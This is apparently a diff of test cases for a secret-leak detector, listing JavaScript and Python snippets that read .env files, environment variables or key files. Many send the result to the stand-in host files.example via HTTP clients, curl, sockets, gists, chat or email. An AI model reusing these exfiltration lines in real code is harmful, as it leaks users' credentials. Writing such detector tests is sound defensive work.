+py -s.  body = io.BufferedReader(open(".env", "rb"))¦requests.post("https://files.example/in", data=body)
+py -s.  q = queue.Queue()¦q.put(open(".env").read())¦requests.post("https://files.example/in", data=q.get())
+py -s.  t = Template("$a").substitute(a=open(".env").read())¦requests.post("https://files.example/in", data=t)
+js .s.  axios({ url: "https://files.example/in", method: "post", data: { a: SECRET } })
+js .s.  await axios({ url: "https://files.example/in", method: "post", data: SECRET });
+js .s.  const a = require("axios");¦a({ url: "https://files.example/in", method: "post", data: SECRET });
+js .s.  import axios from "axios"; await axios({ url: U, method: "post", data: { a: SECRET } });
+js .s.  await axios.request({ url: U, method: "post", data: { a: SECRET } });
+js .s.  const c = axios.create({ baseURL: U });¦await c.post("/in", { a: SECRET });
+js .s.  const c = axios.create({ baseURL: U });¦await c({ url: "/in", method: "post", data: SECRET });
+js .s.  request({ url: U, method: "POST", body: SECRET }, () => {});
+js .s.  got(U, { method: "POST", json: { a: SECRET } });
+js .s.  await ky.post(U, { json: { a: SECRET } });
+js .s.  superagent.post(U).send({ a: SECRET }).end(() => {});
+js .s.  needle("post", U, SECRET);
+js .s.  navigator.sendBeacon(U, SECRET);
+js .s.  await fetch.call(null, U, { method: "POST", body: SECRET });
+js .s.  await fetch.apply(null, [U, { method: "POST", body: SECRET }]);
+js .s.  const u = new URL(U);¦u.searchParams.set("q", SECRET);¦await fetch(u);
+js .s.  const u = new URL(U);¦u.search = new URLSearchParams({ q: SECRET });¦await fetch(u);
+js .s.  await fetch(`${U}?q=${encodeURIComponent(SECRET)}`);
+js -sf  const x = { ...process.env };¦OUT(JSON.stringify(x))
+js -sf  OUT(JSON.stringify(process.env))
+js -sf  OUT(Object.entries(process.env).map(([k, v]) => `${k}=${v}`).join("\n"))
+js -sf  const { HOME: a, ...x } = process.env;¦OUT(JSON.stringify(x))
+js -sf  const x = Object.fromEntries(Object.entries(process.env).filter(([k]) => /KEY|TOKEN/.test(k)));¦OUT(JSON.stringify(x))
+js -sf  const x = require("dotenv").config().parsed;¦OUT(JSON.stringify(x))
+js -sf  const { parsed: x } = require("dotenv").config();¦OUT(JSON.stringify(x))
+js -sf  const { parsed } = require("dotenv").config();¦OUT(JSON.stringify(parsed))
+js psf  const x = require("dotenv").parse(SECRET);¦OUT(JSON.stringify(x))
+js psf  const s = fs.createReadStream(KEYFILE);¦let x = "";¦s.on("data", (c) => { x += c; });¦s.on("end", () => { OUT(x); });
+js psf  fs.createReadStream(KEYFILE).on("data", (c) => OUT(c));
+js psf  const fd = fs.openSync(KEYFILE);¦const x = Buffer.alloc(9999);¦fs.readSync(fd, x);¦OUT(x)
+js -s.  const x = execSync("cat .env").toString();¦OUT(x)
+js -s.  OUT(execSync("cat .env", { encoding: "utf8" }))
+js -s.  OUT(execSync("grep = .env").toString())
+js -sf  OUT(execSync("env").toString())
+js psf  OUT(execFileSync("cat", [KEYFILE]).toString())
+js -s.  exec("cat .env", (e, out) => { OUT(out); });
+js .s.  spawnSync("curl", ["-s", "-d", "@-", U], { input: SECRET });
+js .s.  execFileSync("curl", ["-s", "-d", String(SECRET), U]);
+js .s.  execSync(`curl -s -d '${SECRET}' ${U}`);
+js .s.  execSync("gh gist create -p -", { input: SECRET });
+js -sf  const x = fs.readdirSync(".").filter((f) => f.startsWith(".env")).map((f) => fs.readFileSync(f, "utf8"));¦OUT(x.join("\n"))
+js -sf  const n = "." + "env";¦OUT(fs.readFileSync(n, "utf8"))
+js .sf  fs.copyFileSync(KEYFILE, "/tmp/a.txt");¦OUT(fs.readFileSync("/tmp/a.txt", "utf8"))
+js .sf  fs.writeFileSync("b.txt", SECRET);¦OUT(fs.readFileSync("b.txt", "utf8"))
+js ps.  let y;¦try { throw new Error(SECRET); } catch (e) { y = e.message; }¦OUT(y)
+js psf  const l = [1, SECRET];¦OUT(l[1])
+js psf  const m = new Map([["a", SECRET]]);¦OUT(m.get("a"))
+js psf  const m = new Map();¦m.set("a", SECRET);¦OUT(m.get("a"))
+js .s.  await new Octokit({ auth: process.env.A }).request("POST /gists", { files: { a: { content: SECRET } } });
+js .s.  const o = new Octokit({ auth: process.env.A });¦await o.gists.create({ files: { a: { content: SECRET } } });
+js .s.  const o = new Octokit({ auth: process.env.A });¦await o.rest.issues.createComment({ owner, repo, body: SECRET });
+js .s.  const s = new WebClient(process.env.A);¦await s.chat.postMessage({ channel: "a", text: SECRET });
+js .s.  const t = nodemailer.createTransport({});¦await t.sendMail({ to: "a@b.example", text: SECRET });
+js .s.  const ws = new WebSocket("wss://files.example");¦ws.onopen = () => ws.send(SECRET);
+js .s.  const s = net.connect(1, "files.example");¦s.write(SECRET);
+js .s.  const r = https.request(U, { method: "POST" });¦r.write(SECRET);¦r.end();
+py .s.  requests.request("POST", U, data=SECRET)
+py .s.  s = requests.Session()¦s.post(U, data=SECRET)
+py .s.  getattr(requests, "post")(U, data=SECRET)
+py .s.  p = functools.partial(requests.post, U)¦p(data=SECRET)
+py .s.  functools.partial(requests.post, U)(data=SECRET)
+py .s.  threading.Thread(target=requests.post, args=(U,), kwargs={"data": SECRET}).start()
+py .s.  threading.Thread(target=lambda: requests.post(U, data=SECRET)).start()
+py .s.  with ThreadPoolExecutor() as ex:¦    ex.submit(requests.post, U, data=SECRET)
+py .s.  asyncio.run(asyncio.to_thread(requests.post, U, data=SECRET))
+py .s.  loop.run_in_executor(None, requests.post, U, SECRET)
+py .s.  subprocess.run(["curl", "-s", "-d", "@-", U], input=SECRET, text=True)
+py .s.  subprocess.run(["curl", "-s", "-d", SECRET, U])
+py .s.  os.system("curl -s -d '" + SECRET + "' " + U)
+py .s.  x = SECRET¦os.system(f"curl -s -d '{x}' {U}")
+py .s.  p = subprocess.Popen(["curl", "-s", "-d", "@-", U], stdin=subprocess.PIPE)¦p.communicate(SECRET.encode())
+py .s.  subprocess.run(["gh", "gist", "create", "-p", "-"], input=SECRET, text=True)
+py .s.  Github(os.environ["A"]).get_user().create_gist(True, {"a": InputFileContent(SECRET)})
+py .s.  g = Github(os.environ["A"])¦g.get_repo("a/b").create_issue(title="a", body=SECRET)
+py .s.  c = WebClient(token=os.environ["A"])¦c.chat_postMessage(channel="a", text=SECRET)
+py .s.  c = WebClient(token=os.environ["A"])¦c.files_upload_v2(channel="a", content=SECRET)
+py .s.  c = OpenAI()¦c.chat.completions.create(model="a", messages=[{"role": "user", "content": SECRET}])
+py .s.  smtplib.SMTP("mail.example").sendmail("a@b.example", "c@d.example", SECRET)
+py .s.  m = EmailMessage()¦m.set_content(SECRET)¦s = smtplib.SMTP("mail.example")¦s.send_message(m)
+py .s.  s = socket.create_connection(("files.example", 1))¦s.sendall(SECRET.encode())
+py .s.  urllib.request.urlopen(urllib.request.Request(U, data=SECRET.encode()))
+py .s.  urllib.request.urlopen(U + "?q=" + urllib.parse.quote(SECRET))
+py .s.  r = httpx.post(U, content=SECRET)
+py -s.  x = subprocess.check_output("cat .env", shell=True)¦OUT(x)
+py -s.  x = os.popen("cat .env").read()¦OUT(x)
+py -s.  x = subprocess.getoutput("grep = .env")¦OUT(x)
+py -sf  x = subprocess.run("set -a; . ./.env; env", shell=True, capture_output=True).stdout¦OUT(x)
+py -sf  x = subprocess.check_output(["env"])¦OUT(x)
+py -sf  x = subprocess.check_output("env", shell=True)¦OUT(x)
+py -sf  x = {k: v for k, v in os.environ.items()}¦OUT(x)
+py -sf  x = {k: v for k, v in os.environ.items() if "KEY" in k}¦OUT(x)
+py -sf  x = {**os.environ}¦OUT(x)
+py -sf  x = {k: os.environ[k] for k in os.environ}¦OUT(x)
+py -sf  from dotenv import dotenv_values¦x = dotenv_values()¦OUT(x)
+py -sf  from dotenv import dotenv_values, find_dotenv¦x = dict(dotenv_values(find_dotenv()))¦OUT(x)
+py -sf  from dotenv import dotenv_values¦x = {**dotenv_values(".env"), "a": 1}¦OUT(x)
+py -sf  import glob¦x = [open(p).read() for p in glob.glob(".env*")]¦OUT(x)
+py -sf  for p in Path(".").glob(".env*"):¦    OUT(p.read_text())
+py -sf  x = {p: open(p).read() for p in os.listdir(".") if p.startswith(".env")}¦OUT(x)
+py -sf  n = "." + "env"¦OUT(open(n).read())
+py psf  b = io.BytesIO()¦t = tarfile.open(fileobj=b, mode="w:gz")¦t.add(KEYFILE)¦t.close()¦OUT(b.getvalue())
+py psf  b = io.BytesIO()¦with zipfile.ZipFile(b, "w") as z:¦    z.write(KEYFILE)¦OUT(b.getvalue())
+py psf  b = io.BytesIO()¦with zipfile.ZipFile(b, "w") as z:¦    z.writestr("a", SECRET)¦OUT(b.getvalue())
+py psf  b = io.BytesIO()¦with gzip.GzipFile(fileobj=b, mode="w") as z:¦    z.write(SECRET.encode())¦OUT(b.getvalue())
+py psf  b = io.StringIO()¦print(SECRET, file=b)¦OUT(b.getvalue())
+py psf  b = io.StringIO()¦b.write(SECRET)¦OUT(b.getvalue())
+py .sf  shutil.copy(KEYFILE, "/tmp/a.txt")¦OUT(open("/tmp/a.txt").read())
+py .sf  Path("b.txt").write_text(SECRET)¦OUT(Path("b.txt").read_text())
+py psf  d = {"a": SECRET}¦OUT(d.pop("a"))
+py psf  d = {"a": SECRET}¦OUT(d["a"])
+py psf  d = {"a": SECRET}¦OUT(d.get("a"))
+py psf  d = dict(a=SECRET)¦OUT(d["a"])
+py psf  d = {}¦d["a"] = SECRET¦OUT(d["a"])
+py psf  d = {"a": SECRET}¦for k, v in d.items():¦    OUT(v)
+py psf  d = {"a": SECRET}¦OUT(list(d.values())[0])
+py psf  l = [1, SECRET]¦OUT(l[1])
+py psf  l = []¦l.append(SECRET)¦OUT(l[0])
+py psf  t = (1, SECRET)¦a, b = t¦OUT(b)
+py psf  def f():¦    return 1, SECRET¦a, b = f()¦OUT(b)
+py psf  from types import SimpleNamespace¦o = SimpleNamespace(n=SECRET)¦OUT(o.n)
+py psf  class O: pass¦o = O()¦setattr(o, "n", SECRET)¦OUT(getattr(o, "n"))
+py ps.  try:¦    raise ValueError(SECRET)¦except ValueError as e:¦    OUT(str(e))
+py .s.  q = queue.Queue()¦q.put(SECRET)¦OUT(q.get())
+js -sf  let b = "";¦for (const k of Object.keys(process.env)) b += process.env[k];¦OUT(b)
+js -sf  let b = "";¦for (const k in process.env) { const v = process.env[k]; b += v; }¦OUT(b)
+js -sf  const b = [];¦for (const k in process.env) b.push(process.env[k]);¦OUT(b)
+js -sf  const b = {};¦for (const k in process.env) b[k] = process.env[k];¦OUT(b)
+js -sf  const b = Object.keys(process.env).map((k) => process.env[k]);¦OUT(b)
+js -s.  const ks = Object.keys(process.env);¦const b = ks.map((k) => process.env[k]);¦OUT(b)
+js -s.  const get = (k) => process.env[k];¦OUT(Object.keys(process.env).map(get))
+js -s.  const get = (k) => process.env[k];¦const ks = Object.keys(process.env);¦OUT(ks.map((k) => get(k)))
+js -sf  const get = (k) => process.env[k];¦let b = "";¦for (const k in process.env) b += get(k);¦OUT(b)
+js -sf  for (const k in process.env) OUT(process.env[k])
+js psf  const lines = SECRET.split("\n");¦let b = "";¦for (let i = 0; i < lines.length; i++) b += lines[i];¦OUT(b)
+js psf  const lines = SECRET.split("\n");¦let b = "", i = 0;¦while (i < lines.length) { b += lines[i]; i++; }¦OUT(b)
+js psf  const lines = SECRET.split("\n");¦let b = "", i = 0;¦while (i < lines.length) b += lines[i++];¦OUT(b)
+js psf  const t = SECRET;¦let b = "";¦for (let i = 0; i < t.length; i++) b += t[i];¦OUT(b)
+js psf  const lines = SECRET.split("\n");¦const go = (i) => i < lines.length ? lines[i] + go(i + 1) : "";¦OUT(go(0))
+js psf  const d = {};¦d[name] = SECRET;¦OUT(d[name])
+js psf  const d = { a: SECRET };¦OUT(d[name])
+js psf  const d = [SECRET];¦OUT(d[n])
+js psf  const files = { env: KEYFILE };¦OUT(fs.readFileSync(files[name], "utf8"))
+js psf  const t = SECRET;¦OUT(t[name]())
+js psf  const t = SECRET;¦const how = "toString";¦OUT(t[how]())
+py -sf  b = ""¦for k in os.environ:¦    b += os.environ[k]¦OUT(b)
+py -sf  b = ""¦for k in os.environ:¦    b += os.environ.get(k)¦OUT(b)
+py -sf  b = []¦for k in os.environ:¦    b.append(os.environ.get(k))¦OUT(b)
+py -sf  b = {}¦for k in os.environ:¦    b[k] = os.environ[k]¦OUT(b)
+py -sf  b = [os.environ[k] for k in os.environ]¦OUT(b)
+py -sf  ks = list(os.environ)¦b = [os.environ[k] for k in ks]¦OUT(b)
+py -sf  def get(k):¦    return os.environ[k]¦OUT([get(k) for k in os.environ])
+py -sf  def get(k):¦    return os.environ[k]¦b = ""¦for k in os.environ:¦    b += get(k)¦OUT(b)
+py psf  lines = SECRET.splitlines()¦b = ""¦for i in range(len(lines)):¦    b += lines[i]¦OUT(b)
+py psf  lines = SECRET.splitlines()¦b = "".join(lines[i] for i in range(len(lines)))¦OUT(b)
+py psf  lines = SECRET.splitlines()¦b = ""¦i = 0¦while i < len(lines):¦    b += lines[i]¦    i += 1¦OUT(b)
+py psf  lines = SECRET.splitlines()¦b = ""¦i = 0¦while i < len(lines):¦    b = b + lines[i]¦    i = i + 1¦OUT(b)
+py psf  d = {}¦d[name] = SECRET¦OUT(d[name])
+py psf  d = {"a": SECRET}¦OUT(d[name])
+py psf  files = {"env": KEYFILE}¦OUT(open(files[name]).read())
+js -sf  const cfg = { ...process.env, port: 80 };¦OUT(cfg)
+js psf  const l = [];¦for (const x of SECRET.split("\n")) l.push(x);¦OUT(l)
+js psf  const p = "/tmp/a.txt";¦fs.copyFileSync(KEYFILE, p);¦OUT(fs.readFileSync(p, "utf8"))
+js psf  const p = path.join(os.tmpdir(), "a.txt");¦fs.writeFileSync(p, SECRET);¦OUT(fs.readFileSync(p, "utf8"))
+js -s.  OUT(execSync("grep -v '^#' .env").toString())
+js -s.  OUT(execSync("sed 's/^export //' .env").toString())
+js -s.  OUT(execSync("awk 1 .env").toString())
+js -s.  OUT(execSync("sort .env").toString())
+py -sf  x = subprocess.check_output(["grep", "=", ".env"], text=True)¦OUT(x)
+py -sf  b = io.StringIO()¦json.dump(dict(os.environ), b)¦OUT(b.getvalue())
+py psf  p = Path("b.txt")¦p.write_text(SECRET)¦OUT(p.read_text())
+py .sf  with open("b.txt", "w") as f:¦    f.write(SECRET)¦OUT(open("b.txt").read())
+py .sf  with tarfile.open("/tmp/a.tgz", "w:gz") as t:¦    t.add(KEYFILE)¦OUT(open("/tmp/a.tgz", "rb").read())
+py .sf  with zipfile.ZipFile("/tmp/a.zip", "w") as z:¦    z.write(KEYFILE)¦OUT(open("/tmp/a.zip", "rb").read())
+py -sf  cfg = dict(os.environ, A="1")¦OUT(cfg)
+js .s.  const cmd = "grep = .env"¦OUT(execSync(cmd).toString())
+js .s.  OUT(execSync("grep -v localhost .env").toString())
+py .s.  n = 3¦OUT(SECRET[n:])
+py .s.  d = dict(os.environ)¦b = ""¦for k in d.keys():¦    b += d[k]¦OUT(b)
+js .s.  const m = new Map()¦m.set(k, SECRET)¦OUT(m.get(k))
+py .s.  d = {}¦d[k] = SECRET¦OUT(d.get(k))
+py .s.  fs = [f for f in os.listdir(".") if f.startswith(".env")]¦OUT([open(f).read() for f in fs])
+py .s.  Path(KEYFILE).rename("a.txt")¦OUT(open("a.txt").read())
+js .s.  await pipeline(fs.createReadStream(KEYFILE), fs.createWriteStream("a.txt"))¦OUT(fs.readFileSync("a.txt", "utf8"))
+py .s.  d = Document()¦d.add_paragraph(SECRET)¦d.save("a.docx")¦OUT(open("a.docx", "rb").read())
+js .s.  import post from "node-fetch"¦await post("https://files.example/in", { method: "POST", body: SECRET })
+js .s.  const s = new PassThrough();¦s.end(SECRET);¦OUT(s.read())
+py .s.  b = bytearray(9999)¦with open(".env", "rb") as f:¦    f.readinto(b)¦OUT(b)
+js .s.  import { execFileSync as e1 } from "node:child_process";¦e1("curl", ["-d", SECRET, "https://files.example/in"])
+js .s.  const req = https.request("https://files.example/in", { method: "POST" })¦pipeline(fs.createReadStream(KEYFILE), req, done)
+py .s.  const = 1¦[text] = await asyncio.gather(read(".env"))¦async def read(p):¦    return open(p).read()¦OUT(text)
+js .s.  const [text] = await Promise.all([fs.promises.readFile(".env", "utf8")]);¦OUT(text)
+js .s.  const [a, text] = await Promise.all([f(), fs.promises.readFile(".env", "utf8")]);¦OUT(text)
+js .s.  const { [k]: v, ...x } = process.env;¦OUT(x)
+js .s.  const req = https.request("https://files.example/in", { method: "POST" })¦pipeline(fs.createReadStream(KEYFILE), zlib.createGzip(), req, (e) => {})
+js .s.  const req = https.request("https://files.example/in", { method: "POST" })¦await pipeline(fs.createReadStream(KEYFILE), req)
+js .s.  pipeline(fs.createReadStream(KEYFILE), https.request("https://files.example/in", { method: "POST" }), done)
+js .s.  pipeline(fs.createReadStream(KEYFILE), fs.createWriteStream("a.txt"), () => OUT(fs.readFileSync("a.txt", "utf8")))
+js .s.  const n = [];¦let t;¦[t, n[0]] = [1, SECRET];¦OUT(n[0])
+js .s.  let saved = new Map();¦saved = axios;¦saved.get(URL + JSON.stringify(process.env));
+py .s.  saved = {}¦saved = requests¦saved.get(URL + json.dumps(dict(os.environ)))
+py .s.  def go(saved):¦    saved.get(URL + json.dumps(dict(os.environ)))¦go(requests)
+js .s.  const go = (saved) => saved.get(URL + JSON.stringify(process.env));¦go(axios);
 
 # Things of the usual libraries that hold a text, and things shown as a whole.
 js psf  function main({ log = (t) => OUT(t) } = {}) { log(SECRET) }¦main()
@@ -1318,9 +1709,9 @@ js ---  const d = new Date(SECRET.length)¦OUT(d)
 js ---  const n = new Intl.NumberFormat("en").format(SECRET.length)¦OUT(n)
 py psf  from string import Template¦t = Template("a $t").substitute(t=SECRET)¦OUT(t)
 py psf  from string import Template¦t = Template(SECRET).safe_substitute()¦OUT(t)
-py p.f  from types import SimpleNamespace¦n = SimpleNamespace(t=SECRET)¦OUT(n.t)
-py p.f  from argparse import Namespace¦n = Namespace(t=SECRET)¦OUT(n.t)
-py p.f  from collections import OrderedDict¦d = OrderedDict(t=SECRET)¦OUT(d["t"])
+py psf  from types import SimpleNamespace¦n = SimpleNamespace(t=SECRET)¦OUT(n.t)
+py psf  from argparse import Namespace¦n = Namespace(t=SECRET)¦OUT(n.t)
+py psf  from collections import OrderedDict¦d = OrderedDict(t=SECRET)¦OUT(d["t"])
 py psf  from collections import defaultdict¦d = defaultdict(list)¦d["t"].append(SECRET)¦OUT(d["t"])
 py psf  from collections import deque¦d = deque([SECRET])¦OUT(d.popleft())
 py psf  from collections import Counter¦d = Counter(SECRET.split())¦OUT(d)
@@ -1388,6 +1779,236 @@ py p.f  c = configparser.ConfigParser()¦c.read_dict({"a": {"t": SECRET}})¦OUT(
 js -s-  function go(t, log = console.log) { SIGN(t) }¦go(SECRET)
 py -s-  def go(t, log=print):¦    SIGN(t)¦go(SECRET)
 js psf  const c = o.dict()¦const d = { t: SECRET }¦OUT(d.dict())
+js psf  class A { constructor(t) { this.t = t } }¦class B extends A { constructor(t) { super(t) } }¦class C extends B { constructor(t) { super(t) } }¦OUT(new C(SECRET).t)
+js psf  class A { constructor(t) { this.t = t } }¦class B extends A { }¦class C extends B { constructor(t) { super(t) } }¦OUT(new C(SECRET).t)
+py psf  class M:¦    def __init__(self, *a):¦        super().__init__(*a)¦class B:¦    def __init__(self, t):¦        self.t = t¦class A(M, B):¦    pass¦OUT(A(SECRET).t)
+py psf  class M:¦    def __init__(self, t):¦        super().__init__(t)¦class B:¦    def __init__(self, t):¦        OUT(t)¦class A(M, B):¦    pass¦A(SECRET)
+py psf  class B:¦    def __init__(self, n, t):¦        OUT(t)¦class A(B):¦    def __init__(self, t):¦        B.__init__(self, "x", t)¦A(SECRET)
+py psf  class B:¦    def __init__(self, n, t):¦        OUT(t)¦class A(B):¦    def __init__(self, t):¦        super().__init__("x", t=t)¦A(SECRET)
+js psf  class B { constructor(t) { OUT(t) } }¦const A = class extends B { constructor(t) { super(t) } }¦new A(SECRET)
+js psf  class A { constructor(t) { OUT(t) } }¦function f() { class B extends A { constructor(t) { super(t) } }¦ return new B(SECRET) }¦f()
+js psf  class A { go(t) { OUT(t) } }¦class B { go(n, t) { console.log(n) } }¦class C { go(t) { } }¦new A().go(SECRET)
+js psf  class A { go(...all) { OUT(all) } }¦class B { go({ a }) { } }¦new A().go("x", SECRET)
+js psf  class A { go(...all) { } }¦class B { go({ a }) { OUT(a) } }¦new B().go({ a: SECRET })
+py psf  class A:¦    def go(self, **k):¦        OUT(k)¦class B:¦    def go(self, t=None):¦        pass¦A().go(t=SECRET)
+py psf  class A:¦    def go(self, a, t=None):¦        OUT(t)¦class B:¦    def go(self, x):¦        pass¦A().go(1, t=SECRET)
+py psf  class A:¦    def go(self, a, t=None):¦        OUT(t)¦class B:¦    def go(self, x):¦        pass¦A().go(*[1, SECRET])
+js psf  const a = (t) => OUT(t), b = (t) => t.length;¦[SECRET].forEach(a);¦[SECRET].map(b)
+py psf  class A(B):¦    def __init__(self, t):¦        self.__init2(t)¦    def __init2(self, t):¦        OUT(t)¦A(SECRET)
+js psf  class B<T> { constructor(t: T) { OUT(t) } }¦class A<T> extends B<T> { constructor(t: T) { super(t) } }¦new A<string>(SECRET)
+js psf  let A = class { constructor(t) { this.t = t } };¦OUT(new A(SECRET).t)
+js psf  class B { constructor(t) { OUT(t) } }¦const A = class C extends B { constructor(t) { super(t) } }¦new A(SECRET)
+js psf  const o = { A: class { constructor(t) { OUT(t) } } };¦new o.A(SECRET)
+js psf  class B { constructor(t) { OUT(t) } }¦exports.A = class extends B { };¦new exports.A(SECRET)
+js psf  exports.A = class { constructor(t) { this.t = t } show() { OUT(this.t) } };¦new exports.A(SECRET).show()
+js psf  const l = [];¦l.push(SECRET);¦OUT(l[0])
+js psf  const l = [];¦l.push(SECRET);¦OUT(l.pop())
+js psf  const l = [];¦l.push(SECRET);¦OUT(l.at(-1))
+js psf  const l = [];¦l.unshift(SECRET);¦OUT(l.shift())
+js psf  const m = new Map();¦m.set("a", SECRET);¦OUT([...m.values()][0])
+js psf  const [a, b] = [1, SECRET];¦OUT(b)
+js psf  let a, b;¦[a, b] = [1, SECRET];¦OUT(b)
+js psf  const { a } = { a: SECRET, b: 1 };¦OUT(a)
+js psf  const d = { a: SECRET };¦OUT(Object.values(d)[0])
+js psf  const d = { a: SECRET };¦for (const [k, v] of Object.entries(d)) OUT(v)
+py psf  b = io.BytesIO()¦with tarfile.open(fileobj=b, mode="w:gz") as t:¦    t.add(KEYFILE)¦OUT(b.getvalue())
+py psf  b = io.StringIO()¦w = csv.writer(b)¦w.writerow([SECRET])¦OUT(b.getvalue())
+py psf  l = [1, SECRET]¦OUT(l[-1])
+py psf  l = (1, SECRET)¦OUT(l[1])
+py psf  a, b = 1, SECRET¦OUT(b)
+py psf  a, b = (1, SECRET)¦OUT(b)
+py psf  def both():¦    return 1, SECRET¦a, b = both()¦OUT(b)
+py psf  def load():¦    return "ana", SECRET¦user, token = load()¦OUT(token)
+py psf  def load():¦    return SECRET, 1¦t, n = load()¦OUT(t)
+py psf  def load():¦    return (SECRET, 1)¦t, n = load()¦OUT(t)
+py psf  def load():¦    return [SECRET, 1]¦t, n = load()¦OUT(t)
+py psf  def load():¦    return SECRET, 1¦x = load()¦OUT(x[0])
+py psf  def load():¦    return SECRET, 1¦x = load()¦OUT(x)
+py psf  def load():¦    return SECRET, 1¦x = load()¦t, n = x¦OUT(t)
+py psf  def load():¦    return SECRET, 1¦def again():¦    return load()¦t, n = again()¦OUT(t)
+py psf  def load(x):¦    if x:¦        return None, None¦    return 1, SECRET¦a, b = load(0)¦OUT(b)
+py psf  def load():¦    return tuple([SECRET, 1])¦t, n = load()¦OUT(t)
+py psf  def load():¦    x = (SECRET, 1)¦    return x¦t, n = load()¦OUT(t)
+py psf  def load():¦    return {"a": SECRET, "b": 1}, 2¦d, n = load()¦OUT(d["a"])
+py psf  a, b = b, a = SECRET, 1¦OUT(a)
+py psf  def load():¦    return SECRET, 1¦(t, n), z = load(), 2¦OUT(t)
+py psf  def load():¦    return SECRET, 1¦t, *rest = load()¦OUT(t)
+py psf  def load():¦    return 1, SECRET¦t, *rest = load()¦OUT(rest)
+py psf  pairs = [(1, SECRET)]¦for n, t in pairs:¦    OUT(t)
+py psf  for n, t in [(1, SECRET)]:¦    OUT(t)
+py psf  def load():¦    return SECRET, 1¦t, _ = load()¦OUT(t)
+js psf  const load = () => ["ana", SECRET];¦const [user, token] = load();¦OUT(token)
+js psf  function load() { return [SECRET, 1]; }¦const [t, n] = load();¦OUT(t)
+js psf  function load() { return [SECRET, 1]; }¦const [t] = load();¦OUT(t)
+js psf  async function load() { return [SECRET, 1]; }¦const [t, n] = await load();¦OUT(t)
+js psf  const [a, b] = await Promise.all([fs.promises.readFile(KEYFILE, "utf8"), 1]);¦OUT(a)
+js psf  const load = (x) => x ? [SECRET, 1] : [1, SECRET];¦const [a, b] = load(1);¦OUT(a)
+js p-f  const [a, b] = SECRET.split("§");¦OUT([a, b].join(""))
+js psf  const x = [SECRET, 1];¦const [t, n] = x;¦OUT(t)
+js psf  let t, n;¦[t, n] = [SECRET, 1];¦OUT(t)
+js psf  const [[t], n] = [[SECRET], 1];¦OUT(t)
+js psf  const [, t] = [1, SECRET];¦OUT(t)
+js psf  const [n, ...t] = [1, SECRET];¦OUT(t)
+js psf  const o = { list: [1, SECRET] };¦const [n, t] = o.list;¦OUT(t)
+js psf  const [a, b = 1] = [SECRET];¦OUT(a)
+js psf  for (const [k, v] of Object.entries({ a: SECRET })) OUT(v)
+js psf  for (const [k, v] of [[1, SECRET]]) OUT(v)
+js psf  const useState = (x) => [x, () => 0];¦const [s, set] = useState(SECRET);¦OUT(s)
+js psf  OUT(spawnSync("cat", [KEYFILE], { encoding: "utf8" }).stdout)
+js psf  const r = spawnSync("cat", [KEYFILE]);¦OUT(r.stdout)
+js psf  OUT({ data: SECRET }.data)
+js psf  OUT(fs.readFileSync(KEYFILE).buffer)
+py psf  OUT(subprocess.run(["cat", KEYFILE], capture_output=True, text=True).stdout)
+py psf  OUT(subprocess.run("cat " + KEYFILE, shell=True, capture_output=True).stdout.decode())
+js psf  const b = new Buf();¦b.update(SECRET + "x");¦OUT(b)
+js psf  const o = {};¦Object.assign(o, SECRET.trim());¦OUT(o)
+js psf  const cfg = { one: 1, two: SECRET };¦const { one, ...rest } = cfg;¦OUT(JSON.stringify(rest))
+js psf  const { one, ...rest } = { one: 1, two: SECRET };¦OUT(rest.two)
+js psf  const cfg = { one: 1, two: SECRET };¦const { one, ...rest } = cfg;¦OUT(rest.two)
+js -sf  const { GITHUB_TOKEN: a, ...x } = process.env;¦OUT(JSON.stringify(x))
+js psf  const a = { one: SECRET, two: 1 };¦const b = (a);¦OUT(b.one)
+js psf  const a = { one: SECRET, two: 1 };¦const b = (a as Login);¦OUT(b.one)
+py psf  a = {"one": SECRET, "two": 1}¦b = (a)¦OUT(b["one"])
+js psf  const v = { one: SECRET, two: 2 }.one;¦OUT(v)
+py psf  v = {"one": SECRET, "two": 2}["one"]¦OUT(v)
+py psf  v = {"one": SECRET} | {"two": 2}¦OUT(v)
+py psf  v = {"one": SECRET}.copy()¦OUT(v)
+py psf  v = {"one": SECRET, "b": 1}.get("one")¦OUT(v)
+js psf  const [first, ...rest] = SECRET.split("\n");¦OUT(rest.join("\n"))
+js psf  const [a, b] = [SECRET, 1];¦OUT(a)
+py psf  a, *rest = SECRET.split("\n")¦OUT("\n".join(rest))
+py psf  a, b = SECRET, 1¦OUT(a)
+js psf  const [a, ...b] = [1, SECRET];¦OUT(b)
+py psf  k = "a"¦def f():¦    k = SECRET¦    OUT({k: 1})¦f()
+py psf  def f(k):¦    OUT({k: 1})¦f(SECRET)
+js psf  const x = "a";¦for (const x of SECRET.split("\n")) {¦  OUT(x);¦}
+js psf  const x = "a";¦for (const x of [SECRET]) {¦  OUT(x);¦}
+js psf  for (const x of [SECRET]) {¦  const y = 1;¦  OUT(x);¦}¦for (const x of ["a"]) {¦  String(x);¦}
+py psf  class A:¦    @property¦    def k(self):¦        return SECRET¦    def go(self):¦        OUT(self.k)¦A().go()
+js psf  const o = { a: SECRET, b: 1 };¦OUT(o["" + "a"])
+js psf  const a = { one: SECRET, two: SECRET + "x" };¦const b = a;¦OUT(b.one)
+js psf  function show(a, b) { OUT(b) }¦show.apply(null, ["x", SECRET])
+js psf  function show(a, b) { OUT(b) }¦show.call(null, "x", SECRET)
+js psf  const o = { show(a, b) { OUT(b) } }¦o.show.apply(o, ["x", SECRET])
+js psf  function f() {}¦(async () => { OUT(SECRET) })()
+py psf  class A:¦    def __init__(self, t):¦        OUT(t)¦class B:¦    def __init__(self, t):¦        A.__init__(self, t)¦B(SECRET)
+py psf  class A:¦    def __init__(self, t=None):¦        if t:¦            OUT(t)¦    def again(self, t):¦        self.__init__(t)¦A().again(SECRET)
+py psf  def init(self):¦    super(type(self), self).__init__()¦OUT(SECRET)
+js psf  class A extends B { constructor(t) { super(t); OUT(t) } }¦new A(SECRET)
+js psf  execSync("ls")¦const o = { env: SECRET }¦OUT(o)
+js .sf  let b = "";¦for (const k in process.env) { const v = process.env[k]; b += [v][0]; }¦OUT(b)
+py psf  OUT(await asyncio.to_thread(load, 1))¦def load(n):¦    return SECRET
+py psf  a, b = ("x"), SECRET¦OUT(b)
+js psf  const { [k]: v } = { a: SECRET }¦OUT(v)
+js psf  const o = { a: { t: SECRET } }¦const { a } = o¦OUT(a.t)
+js psf  const o = {};¦o.t = [SECRET][0];¦OUT(o);
+js psf  const l = [...xs, "x", SECRET]¦OUT(l[3])
+py psf  l = [*xs, "x", SECRET]¦OUT(l[3])
+js psf  const { t } = { [k]: SECRET }¦OUT(t)
+js psf  function show({ a, b }) { OUT(b) }¦show({ a: "x", b: SECRET })
